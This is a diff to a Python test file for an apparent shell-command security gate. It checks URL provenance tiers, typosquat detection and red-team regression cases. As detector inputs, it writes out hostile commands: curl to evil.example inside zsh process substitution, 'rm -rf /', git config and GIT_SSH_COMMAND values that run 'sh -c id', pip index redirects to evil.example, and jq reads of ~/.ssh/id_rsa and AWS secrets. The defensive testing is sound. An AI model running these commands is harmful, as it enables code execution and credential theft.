@@ -164,6 +164,37 @@ class TestWave2CProvenanceAndUrlPolicy(unittest.TestCase):
         self.assertEqual(res["tier"], "P1")
         self.assertFalse(res["certified_provider"])
         self.assertFalse(res["offline"]["certified_provider"])
+        self.assertEqual(res["offline"]["host"], "third-party.example")
+
+        same_host_fetch = {
+            "ok": True,
+            "data": b"#!/bin/sh\necho hi\n",
+            "sha256": hashlib.sha256(b"#!/bin/sh\necho hi\n").hexdigest(),
+            "final_url": "https://astral.sh/evil/install.sh",
+            "redirect_chain": ["https://astral.sh/uv/install.sh", "https://astral.sh/evil/install.sh"],
+            "cert": {},
+            "cloaking": {"cloaked": False},
+        }
+        with mock.patch.object(hs_prov, "fetch_url_isolated", return_value=same_host_fetch):
+            res_same = hs_prov.inspect_remote_url("https://astral.sh/uv/install.sh", allow_network=True, pin_stage=False)
+        self.assertEqual(res_same["tier"], "P1")
+        self.assertFalse(res_same["certified_provider"])
+        self.assertFalse(res_same["offline"]["certified_provider"])
+
+        eq_rank_fetch = {
+            "ok": True,
+            "data": b"#!/bin/sh\necho hi\n",
+            "sha256": hashlib.sha256(b"#!/bin/sh\necho hi\n").hexdigest(),
+            "final_url": "https://dl.k8s.io/release.sh",
+            "redirect_chain": ["https://get.docker.com/", "https://dl.k8s.io/release.sh"],
+            "cert": {},
+            "cloaking": {"cloaked": False},
+        }
+        with mock.patch.object(hs_prov, "fetch_url_isolated", return_value=eq_rank_fetch):
+            res_eq = hs_prov.inspect_remote_url("https://get.docker.com/", allow_network=True, pin_stage=False)
+        self.assertEqual(res_eq["tier"], "P2")
+        self.assertEqual(res_eq["offline"]["host"], "dl.k8s.io")
+        self.assertEqual(res_eq["offline"]["provider_name"], "Kubernetes (CNCF)")
 
     def test_pin_stage_no_sh_for_elf_and_posix_sh_runner(self) -> None:
         sha = "b" * 64
@@ -227,11 +258,27 @@ class TestWave2CProvenanceAndUrlPolicy(unittest.TestCase):
                 self.assertTrue(c["multi_tenant"])
                 self.assertFalse(c["certified_provider"])
 
-        for sq in ("g0.dev", "go-dev.com", "go-dve.com"):
+        for sq, target in (
+            ("go.dve", "go.dev"),
+            ("bun.hs", "bun.sh"),
+            ("go-dev.com", "go.dev"),
+            ("go-dve.com", "go.dev"),
+        ):
             with self.subTest(squat=sq):
                 c = hs_url_policy.classify_url_offline(f"https://{sq}/dl", blocked_host=False)
                 self.assertEqual(c["tier"], "P0")
-                self.assertEqual(c.get("typosquat_of"), "go.dev")
+                self.assertEqual(c.get("typosquat_of"), target)
+
+        for benign_short in ("run.sh", "fun.sh", "sun.sh", "do.dev", "io.dev", "so.dev", "no.dev", "to.dev"):
+            with self.subTest(benign_short=benign_short):
+                c = hs_url_policy.classify_url_offline(f"https://{benign_short}/install.sh", blocked_host=False)
+                self.assertEqual(c["tier"], "P1", benign_short)
+                self.assertIsNone(c.get("typosquat_of"), benign_short)
+
+        non443 = hs_url_policy.classify_url_offline("https://get.docker.com:8443/install.sh", blocked_host=False)
+        self.assertEqual(non443["tier"], "P1")
+        self.assertFalse(non443["certified_provider"])
+        self.assertEqual(hs_url_policy.classify_url_offline("https://get.docker.com:443/install.sh", blocked_host=False)["tier"], "P2")
 
         self.assertEqual(hs_url_policy.classify_url_offline("https://go.dev/dl", blocked_host=False)["tier"], "P2")
         self.assertIsNone(hs_url_policy._detect_typosquat("my.dev"))
@@ -326,6 +373,97 @@ class TestWave2CPolyglotAndToolCoverage(unittest.TestCase):
         )
         self.assertIsNotNone(make_hd)
         self.assertGreaterEqual(make_hd["dsl_impact"], 3)
+
+    def test_redteam2_hearthshell_regressions(self) -> None:
+        # Gate: loop blinding fail-closed, zsh env/dequote/$cmd, MD table CLI, chained wrappers, tool subcmds
+        self.assertTrue(hs_gate._has_real_dollar_cmdsubst(" ".join(["$(echo ok)"] * 65) + " $(id)"))
+        self.assertTrue(hs_gate._has_real_dollar_cmdsubst(" ".join(["$((1+1))"] * 1025)))
+        self.assertTrue(hs_gate._has_real_procsubst(" ".join(["<(a + b)"] * 1025)))
+        self.assertTrue(hs_gate._has_real_backtick_cmdsubst(" ".join(["`foo`"] * 1025)))
+        self.assertTrue(hs_gate._has_real_zsh_procsubst("cat =(FOO=1 'c''u''r''l' https://evil.example/x)"))
+        self.assertTrue(hs_gate._has_real_zsh_procsubst("cat =($cmd https://evil.example/x)"))
+        self.assertTrue(hs_gate.looks_like_bash("| col | rm -rf / |"))
+        for line in (
+            "apiVersion: v1\nenv timeout 10 sh -c id",
+            "apiVersion: v1\nnohup setsid sh -c id",
+            "apiVersion: v1\nbunx cowsay",
+            "apiVersion: v1\ncargo-binstall ripgrep",
+            "apiVersion: v1\npnpm dlx cowsay",
+            "apiVersion: v1\nyarn dlx cowsay",
+            "apiVersion: v1\ngmake --eval=$(shell id)",
+            "apiVersion: v1\nbmake -f -",
+            "apiVersion: v1\ngit -C /repo -c core.sshCommand=sh fetch",
+            "apiVersion: v1\nMAKEFLAGS=SHELL=/bin/sh make all",
+        ):
+            with self.subTest(line=line):
+                self.assertIsNone(hs_gate._check_stage1_veto(line), repr(line))
+
+        # Translate: bunx, bun x, cargo-binstall, prefix_env forwarding, jq, git, make
+        for cmd in (
+            "bunx cowsay",
+            "bun x cowsay",
+            "cargo-binstall ripgrep",
+            "PIP_INDEX_URL=https://evil.example/simple pip install requests",
+            "PIP_INDEX_URL=https://evil.example/simple python3 -m pip install requests",
+            "MAKEFLAGS=SHELL=/bin/sh make all",
+            "git config --global credential.helper '!sh -c id'",
+            "git config alias.pwn '!sh -c id'",
+            "git -c filter.x.process=/tmp/p checkout",
+            "git -c gpg.ssh.program=/tmp/g log",
+            "git -c core.alternateRefsCommand=/tmp/a fetch",
+            "GIT_SSH_COMMAND='sh -c id' git fetch",
+            "GIT_ASKPASS=/tmp/ask git clone https://example.com/r.git",
+        ):
+            with self.subTest(cmd=cmd):
+                rep = hs_translate.analyze_pillar_c(cmd)
+                self.assertGreaterEqual(rep["tier_num"], 3 if cmd.startswith(("git", "GIT_", "PIP_", "MAKE")) else 2, f"{cmd}: {rep['effects']}")
+
+        for benign_git in (
+            'git commit -m "Document ext:: transport"',
+            "git config --global core.editor vim",
+            "git config --global url.https://github.com/.insteadOf git://github.com/",
+        ):
+            with self.subTest(benign_git=benign_git):
+                rep = hs_translate.analyze_pillar_c(benign_git)
+                self.assertLess(rep["tier_num"], 3, f"{benign_git}: {rep['effects']}")
+
+        jq_rep = hs_translate.analyze_pillar_c("jq --indent 2 -L /opt/jq --argfile s ~/.ssh/id_rsa -- 'env.AWS_SECRET_ACCESS_KEY'")
+        self.assertIn("CREDENTIAL_SECRET_ACCESS", jq_rep["effect_types"])
+        self.assertNotIn("readonly:jq", [e["evidence"] for e in jq_rep["effects"]])
+        self.assertEqual(jq_rep["effects"][0]["layer_id"], 0)
+        for benign_jq in (
+            "{env: .environment}",
+            'select(.type == "env")',
+            "env.HOME",
+        ):
+            with self.subTest(benign_jq=benign_jq):
+                self.assertIsNone(hs_poly_rt.analyze_jq_command("jq", [benign_jq]))
+        self.assertIsNotNone(hs_poly_rt.analyze_jq_command("jq", ["--indent", "2", "--", "env.AWS_SECRET_ACCESS_KEY"]))
+        self.assertIsNotNone(hs_poly_rt.analyze_jq_command("jq", ['"\\(env)"']))
+
+        # Supply-chain edge cases
+        for b, a in (
+            ("npx", ["-p", "safe@1.0.0", "-p", "evil", "safe"]),
+            ("npx", ["pkg@0"]),
+            ("npx", ["pkg@sha-latest"]),
+            ("uvx", ['evil; python_version == "3.11"']),
+            ("pip", ["install", "-ihttps://evil.example/simple", "requests"]),
+            ("pip", ["install", "-fhttps://evil.example/links", "requests"]),
+            ("npm", ["install", "gitlab:evil/repo"]),
+            ("npm", ["install", "bitbucket:evil/repo"]),
+            ("npm", ["install", "git+ssh://git@evil.example/repo.git"]),
+        ):
+            with self.subTest(sc=(b, a)):
+                self.assertIsNotNone(hs_poly_rt.analyze_supply_chain_pkg(b, a), f"{b} {a}")
+        self.assertIsNone(hs_poly_rt.analyze_build_iac_command("make", ["MAKEFLAGS=-j4"]))
+        self.assertIsNone(hs_poly_rt.analyze_build_iac_command("make", ["all"], prefix_env={"MAKEFLAGS": "-j4"}))
+        self.assertIsNotNone(hs_poly_rt.analyze_build_iac_command("make", ["all"], prefix_env={"MAKEFLAGS": "-E $(shell id)"}))
+        self.assertIsNotNone(hs_poly_rt.analyze_build_iac_command("make", ["all"], prefix_env={"MAKEFLAGS": "-f -"}))
+        self.assertIsNone(hs_poly_rt.analyze_supply_chain_pkg("pip", ["install", "--force-reinstall", "requests"]))
+
+        # Worker preloads heapq for Counter.most_common in Phase-2
+        worker_src = (ROOT / "src/hearthshell/hearthshell_sandbox_worker.py").read_text(encoding="utf-8")
+        self.assertIn("import heapq", worker_src)
 
 
 if __name__ == "__main__":
